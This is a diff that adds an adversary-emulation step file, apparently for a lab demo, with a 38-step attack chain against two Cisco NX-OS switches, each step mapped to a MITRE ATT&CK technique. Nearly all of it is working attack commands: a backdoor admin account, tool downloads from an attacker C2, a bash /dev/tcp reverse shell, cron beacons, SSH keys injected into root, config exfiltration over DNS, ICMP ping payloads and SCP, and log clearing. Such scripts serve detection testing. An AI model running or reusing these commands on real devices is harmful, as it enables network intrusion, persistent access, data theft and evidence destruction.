@@ -1,0 +1,260 @@
+# File: steps/nxos/demo_all_operations.txt
+# DEMO_ORG Demo — Complete Attack Chain (38 steps) — CAR_Lab variant
+# Uses: run bash sudo ip netns exec management <cmd> for all bash calls
+#
+# Target flow:
+#   SW1  — phases 1, 2, 3, 4, 4b, 5, 6a  (same SSH session throughout)
+#   SW2  — phases 3→5 run INSIDE the SW1 session via lateral SSH tunnel
+#           phase 6b uses a fresh direct connection to SW2
+#
+# Phase 1  (steps  1-4 ) : SW1 Reconnaissance                → target SW1
+# Phase 2  (steps  5-7 ) : SW1 Backdoor & Persistence        → target SW1
+# Phase 3  (steps  8-11) : Lateral move + SW2 Recon          → target SW1 (shell inside SW2)
+# Phase 4  (steps 12-18) : SW2 Collection & Setup            → target SW1 (shell inside SW2)
+# Phase 4b (steps 19-25) : SW2 Persistence                   → target SW1 (shell inside SW2)
+# Phase 5  (steps 26-32) : SW2 Exfiltration                  → target SW1 (step 32 exits SW2)
+# Phase 6a (steps 33-34) : SW1 Log Clear & Backdoor Removal  → target SW1 (back on SW1 after exit)
+# Phase 6b (steps 35-38) : SW2 Log Clear & Artifact Removal  → target SW2 (fresh direct connect)
+
+# ---------------------------------------------------------------------------
+# Phase 1 — SW1 Reconnaissance
+# ---------------------------------------------------------------------------
+
+@step 1 Discover Neighbors via CDP on SW1
+@ttp T1018 - Remote System Discovery
+send log "SYS_TEST:Phase 1 START SW1 Reconnaissance"
+send log "DIAG_TEST:Start:Phase1:SW1 Reconnaissance"
+show cdp neighbors
+show cdp neighbors detail | head lines 50
+
+@step 2 Gather System Information on SW1
+@ttp T1082 - System Information Discovery
+show version
+
+@step 3 Check Guestshell Availability on SW1
+@ttp T1059.004 - Command and Scripting Interpreter: Unix Shell
+show guestshell detail
+
+@step 4 Host Discovery via Ping Sweep on SW1
+@ttp T1018 - Remote System Discovery
+run bash sudo ip netns exec management bash
+for i in {64..80}; do ping -c 1 -w 1 10.87.47.$i | grep "bytes from"; done
+exit
+send log "DIAG_TEST:Stop:Phase1:SW1 Reconnaissance"
+send log "SYS_TEST:Phase 1 STOP SW1 Reconnaissance"
+
+@step 5 Create Backdoor Admin Account on SW1
+@ttp T1136.001 - Create Account: Local Account
+send log "SYS_TEST:Phase 2 START SW1 Backdoor and Persistence"
+send log "DIAG_TEST:Start:Phase2:SW1 Backdoor and Persistence"
+config t
+username backdoor_admin password REPLACE_WITH_LAB_PASSWORD
+username backdoor_admin role network-admin
+end
+
+@step 6 Stage Attack Tool from C2 to SW1 Bootflash
+@ttp T1105 - Ingress Tool Transfer
+delete bootflash:foo.txt no-prompt
+copy scp://<C2_User>:<C2_Password>@<Attacker_C2_IP>/tmp/sw2.txt bootflash:foo.txt vrf management
+dir bootflash:foo.txt
+
+@step 7 Verify Backdoor Account Created and Role Assigned
+@ttp T1087.001 - Local Account Discovery
+show users
+show user-account
+send log "DIAG_TEST:Stop:Phase2:SW1 Backdoor and Persistence"
+send log "SYS_TEST:Phase 2 STOP SW1 Backdoor and Persistence"
+
+@step 8 SSH from SW1 to SW2 via Lateral Movement
+@ttp T1021.004 - Remote Services: SSH
+send log "SYS_TEST:Phase 3 START Lateral Movement and SW2 Reconnaissance"
+send log "DIAG_TEST:Start:Phase3:Lateral Movement and SW2 Reconnaissance"
+ssh <SW2_User>@<SW2_IP> vrf management
+
+@step 9 Gather System Information on SW2
+@ttp T1082 - System Information Discovery
+show version
+
+@step 10 Discover Neighbor Details via CDP on SW2
+@ttp T1018 - Remote System Discovery
+show cdp neighbors detail | head lines 50
+
+@step 11 Dump Running Configuration on SW2 (first 50 lines)
+@ttp T1005 - Data from Local System
+show running-config | head lines 50
+send log "DIAG_TEST:Stop:Phase3:Lateral Movement and SW2 Reconnaissance"
+send log "SYS_TEST:Phase 3 STOP Lateral Movement and SW2 Reconnaissance"
+
+@step 12 Check Guestshell Status on SW2
+@ttp T1059.004 - Command and Scripting Interpreter: Unix Shell
+send log "SYS_TEST:Phase 4 START SW2 Collection and Setup"
+send log "DIAG_TEST:Start:Phase4:SW2 Collection and Setup"
+show guestshell detail
+
+@step 13 Enable Guestshell on SW2 and Verify Active
+@ttp T1059.004 - Command and Scripting Interpreter: Unix Shell
+config t
+guestshell enable
+end
+run bash sudo ip netns exec management bash -c 'for i in $(seq 1 15); do sleep 1; vsh -c "show guestshell detail" 2>/dev/null | grep -qi "Activated" && echo "Guestshell ready after ${i}s" && break || echo "Waiting ${i}s..."; done'
+show guestshell detail
+
+@step 14 Create Capture Directory in Guestshell
+@ttp T1083 - File and Directory Discovery
+guestshell run bash -c 'mkdir -p /bootflash/captures'
+
+@step 15 Capture Traffic via Ethanalyzer on SW2
+@ttp T1040 - Traffic Sniffing
+ethanalyzer local interface inband limit-captured-frames 20 write bootflash:ethanalyzer_capture.pcap
+guestshell run bash -c 'ls -lh /bootflash/ethanalyzer_capture.pcap'
+
+@step 16 Capture Live Traffic via TCPDUMP (10 packets, 30s timeout)
+@ttp T1040 - Traffic Sniffing
+guestshell run bash -c 'sudo timeout 30 tcpdump -i any -c 10 -w /bootflash/captures/sw2_traffic.pcap 2>&1 || true'
+
+@step 17 Verify PCAP File Created and Valid
+@ttp T1083 - File and Directory Discovery
+guestshell run bash -c 'ls -lh /bootflash/captures/'
+guestshell run bash -c 'file /bootflash/captures/sw2_traffic.pcap'
+guestshell run bash -c 'file /bootflash/ethanalyzer_capture.pcap'
+
+@step 18 Stage SW2 Running Configuration to Bootflash
+@ttp T1005 - Data from Local System
+send log "DIAG_TEST:Stop:Phase4:SW2 Collection and Setup"
+send log "SYS_TEST:Phase 4 STOP SW2 Collection and Setup"
+delete bootflash:sw2_running_config.txt no-prompt
+copy running-config bootflash:sw2_running_config.txt
+
+@step 19 Stage Attack Tool from C2 to SW2 Bootflash
+@ttp T1105 - Ingress Tool Transfer
+send log "SYS_TEST:Phase 4b START SW2 Persistence"
+send log "DIAG_TEST:Start:Phase4b:SW2 Persistence"
+copy scp://<C2_User>:<C2_Password>@<Attacker_C2_IP>/tmp/sw2.txt bootflash:foo.txt vrf management
+guestshell run bash -c 'ls -lh /bootflash/foo.txt'
+
+@step 20 Install Cron Heartbeat and Start Cron Daemon
+@ttp T1053.003 - Scheduled Task/Job: Cron
+run bash sudo ip netns exec management sh -c 'printf "* * * * * curl -s http://<Attacker_C2_IP>:8080/heartbeat/sw2 >> /tmp/heartbeat.log\n* * * * * sleep 30 && curl -s http://<Attacker_C2_IP>:8080/heartbeat/sw2 >> /tmp/heartbeat.log\n" > /bootflash/demo_cron.txt'
+guestshell run bash -c 'crontab /bootflash/demo_cron.txt; echo crontab_installed'
+guestshell run bash -c 'sudo pkill crond; sleep 1; sudo /usr/sbin/crond; echo crond_restarted'
+guestshell run bash -c 'pgrep crond; echo crond_check_done'
+
+@step 21 Verify Cron Job Installed and Test Heartbeat Manually
+@ttp T1053.003 - Scheduled Task/Job: Cron
+guestshell run bash -c 'crontab -l | grep heartbeat && echo "Cron job confirmed"'
+guestshell run bash -c 'curl -s http://<Attacker_C2_IP>:8080/heartbeat/sw2 && echo "Heartbeat reachable"'
+
+@step 22 Launch Reverse Shell from SW2 Guestshell to C2
+@ttp T1059.004 - Command and Scripting Interpreter: Unix Shell
+run bash sudo ip netns exec management bash -c 'echo "#!/bin/bash" > /bootflash/demo_revshell.sh; echo "nohup bash -c \"bash -i >& /dev/tcp/<Attacker_C2_IP>/65432 0>&1\" 2>/dev/null &" >> /bootflash/demo_revshell.sh; chmod +x /bootflash/demo_revshell.sh'
+run bash sudo ip netns exec management bash /bootflash/demo_revshell.sh
+guestshell run bash -c 'sleep 2 && pgrep -a bash && echo Reverse shell initiated - C2 listener will receive connection'
+
+@step 23 Create Linux OS User and Inject SSH Authorized Key
+@ttp T1136.001 - Create Account: Local Account
+run bash sudo ip netns exec management bash -c 'useradd -M -s /bin/bash -K MAIL_DIR=/dev/null demo_svc_user 2>/dev/null || true'
+run bash sudo ip netns exec management bash -c 'echo "demo_svc_user:REPLACE_WITH_LAB_PASSWORD" | chpasswd 2>/dev/null || true'
+run bash sudo ip netns exec management mkdir -p /home/demo_svc_user/.ssh || true
+run bash sudo ip netns exec management chmod 700 /home/demo_svc_user/.ssh || true
+run bash sudo ip netns exec management sh -c 'echo "ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABgQC2demo-backdoor@c2" >> /home/demo_svc_user/.ssh/authorized_keys' || true
+run bash sudo ip netns exec management chmod 600 /home/demo_svc_user/.ssh/authorized_keys || true
+
+@step 24 Inject SSH Authorized Key into Root Account
+@ttp T1098.004 - Account Manipulation: SSH Authorized Keys
+run bash sudo ip netns exec management mkdir -p /root/.ssh || true
+run bash sudo ip netns exec management sh -c 'echo "ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABgQC2demo-backdoor@c2" >> /root/.ssh/authorized_keys' || true
+run bash sudo ip netns exec management chmod 600 /root/.ssh/authorized_keys || true
+run bash sudo ip netns exec management sh -c 'cat /root/.ssh/authorized_keys | grep demo && echo "Root SSH key injected"' || true
+
+@step 25 Start Non-Standard SSHD on Port 57722
+@ttp T1571 - Non-Standard Port
+run bash sudo ip netns exec management sh -c 'cp /etc/ssh/sshd_config /var/tmp/sshd_config_demo && echo "Port 57722" >> /var/tmp/sshd_config_demo && echo "ListenAddress 0.0.0.0" >> /var/tmp/sshd_config_demo && /usr/sbin/sshd -f /var/tmp/sshd_config_demo &' || true
+run bash sudo ip netns exec management ss -tlnp 2>/dev/null | grep 57722 || echo "sshd-57722 not confirmed yet"
+send log "DIAG_TEST:Stop:Phase4b:SW2 Persistence"
+send log "SYS_TEST:Phase 4b STOP SW2 Persistence"
+
+@step 26 DNS Exfiltration of SW2 Startup Config via NX-OS Bash (nslookup)
+@ttp T1048.003 - Exfiltration Over Alternative Protocol: DNS
+send log "SYS_TEST:Phase 5 START SW2 Exfiltration"
+send log "DIAG_TEST:Start:Phase5:SW2 Exfiltration"
+run bash sudo ip netns exec management bash
+cat /var/sysmgr/startup-cfg/ascii/system.cfg | base64 | fold -w 60 | head -25 | while read line; do sleep $((RANDOM % 4 + 1)) && nslookup $line.exfil.attacker.com <Attacker_C2_IP>; done; echo DNS nslookup exfil complete
+exit
+
+@step 27 ICMP Exfiltration via DNS Hostname Encoding (ping covert channel)
+@ttp T1048.001 - Exfiltration Over Alternative Protocol: ICMP
+run bash sudo ip netns exec management bash
+cp /etc/resolv.conf /tmp/resolv.conf.bak; echo "nameserver <Attacker_C2_IP>" > /etc/resolv.conf; echo '#!/bin/sh' > /bootflash/demo_icmp_exfil.sh; echo 'cat /bootflash/sw2_running_config.txt | base64 -w 0 | tr "+/" "-_" | fold -w 30 | head -25 | while read line; do ping -c 1 -W 1 ${line}.exfil.attacker.com > /dev/null 2>&1; sleep $((RANDOM % 4 + 1)); done' >> /bootflash/demo_icmp_exfil.sh; echo 'echo ICMP DNS exfil complete - config transmitted via hostname DNS lookup' >> /bootflash/demo_icmp_exfil.sh; chmod +x /bootflash/demo_icmp_exfil.sh; cp /tmp/resolv.conf.bak /etc/resolv.conf
+bash /bootflash/demo_icmp_exfil.sh
+exit
+
+@step 28 ICMP Exfiltration via Ping Payload Embedding (data in ICMP body)
+@ttp T1048.001 - Exfiltration Over Alternative Protocol: ICMP
+run bash sudo ip netns exec management bash
+cat /var/sysmgr/startup-cfg/ascii/system.cfg | od -A n -t x1 | tr -d ' \n' | fold -w 32 | head -20 | while read line; do sleep $((RANDOM % 3 + 1)) && ping -c 1 -p $line <Attacker_C2_IP>; done
+exit
+
+@step 29 Exfiltrate Running Config via SCP to C2
+@ttp T1020 - Automated Exfiltration
+copy running-config scp://<C2_User>:<C2_Password>@<Attacker_C2_IP>/tmp/sw2_running_config.txt vrf management
+
+@step 30 Exfiltrate PCAP via SCP to C2
+@ttp T1020 - Automated Exfiltration
+copy bootflash:captures/sw2_traffic.pcap scp://<C2_User>:<C2_Password>@<Attacker_C2_IP>/tmp/sw2_traffic.pcap vrf management
+
+@step 31 Confirm Both Exfiltration Transfers Completed
+@ttp T1005 - Data from Local System
+guestshell run bash -c 'ls -lh /bootflash/ethanalyzer_capture.pcap'
+guestshell run bash -c 'ls -lh /bootflash/captures/sw2_traffic.pcap'
+
+@step 32 Exit SW2 SSH Session — Return to SW1
+@ttp T1021.004 - Remote Services: SSH
+send log "DIAG_TEST:Stop:Phase5:SW2 Exfiltration"
+send log "SYS_TEST:Phase 5 STOP SW2 Exfiltration"
+exit
+
+@step 33 Clear System Log on SW1 and Verify
+@ttp T1070.003 - Indicator Removal: Clear Command History
+send log "SYS_TEST:Phase 6a START SW1 Log Clear and Backdoor Removal"
+send log "DIAG_TEST:Start:Phase6a:SW1 Log Clear and Backdoor Removal"
+clear logging logfile
+show logging logfile | head lines 10
+
+@step 34 Remove Backdoor Admin Account and Tool Artifacts from SW1
+@ttp T1098 - Account Manipulation
+no username backdoor_admin
+delete bootflash:foo.txt no-prompt
+show user-account
+send log "DIAG_TEST:Stop:Phase6a:SW1 Log Clear and Backdoor Removal"
+send log "SYS_TEST:Phase 6a STOP SW1 Log Clear and Backdoor Removal"
+
+@step 35 Clear System Log on SW2 and Verify
+@ttp T1070.003 - Indicator Removal: Clear Command History
+send log "SYS_TEST:Phase 6b START SW2 Log Clear and Artifact Removal"
+send log "DIAG_TEST:Start:Phase6b:SW2 Log Clear and Artifact Removal"
+clear logging logfile
+show logging logfile | head lines 10
+
+@step 36 Remove Cron Jobs, Kill Reverse Shell and SOCKS Proxy
+@ttp T1070.004 - Indicator Removal: File Deletion
+guestshell run bash -c 'crontab -r; pkill -f "bash -i"; pkill -f "ssh.*-D"; echo Cron and shell channels cleared'
+delete bootflash:demo_cron.txt no-prompt
+guestshell run bash -c 'crontab -l; echo crontab_check_done'
+
+@step 37 Kill Non-Standard SSHD and Remove Linux User and SSH Keys
+@ttp T1070.004 - Indicator Removal: File Deletion
+run bash sudo ip netns exec management pkill -f "sshd -f /var/tmp" || true
+run bash sudo ip netns exec management userdel -r demo_svc_user 2>/dev/null || true
+run bash sudo ip netns exec management rm -f /root/.ssh/authorized_keys /var/tmp/sshd_config_demo || true
+run bash sudo ip netns exec management sh -c 'id demo_svc_user 2>/dev/null && echo "WARNING: user still exists" || echo "Linux user and SSH keys removed"' || true
+
+@step 38 Remove All Bootflash and Temp Artifacts from SW2 and Verify
+@ttp T1070.004 - Indicator Removal: File Deletion
+run bash sudo ip netns exec management rm -f /bootflash/resolv_c2.conf /bootflash/demo_nslookup_exfil.sh /bootflash/demo_icmp_exfil.sh /bootflash/demo_icmp_payload.sh /bootflash/demo_revshell.sh /bootflash/demo_socks_check.sh /bootflash/demo_ssh_pass.sh /bootflash/demo_socks_setup.sh /tmp/resolv.conf.nxos.bak 2>/dev/null || true
+guestshell run bash -c 'rm -f /bootflash/sw2_running_config.txt /bootflash/ethanalyzer_capture.pcap /bootflash/foo.txt; rm -rf /bootflash/captures/; rm -f /tmp/heartbeat.log /tmp/resolv.conf.bak /tmp/demo_ssh_pass.sh; echo SW2_artifacts_removed'
+guestshell run bash -c 'ls /bootflash/'
+guestshell disable
+y
+show guestshell detail
+send log "DIAG_TEST:Stop:Phase6b:SW2 Log Clear and Artifact Removal"
+send log "SYS_TEST:Phase 6b STOP SW2 Log Clear and Artifact Removal"
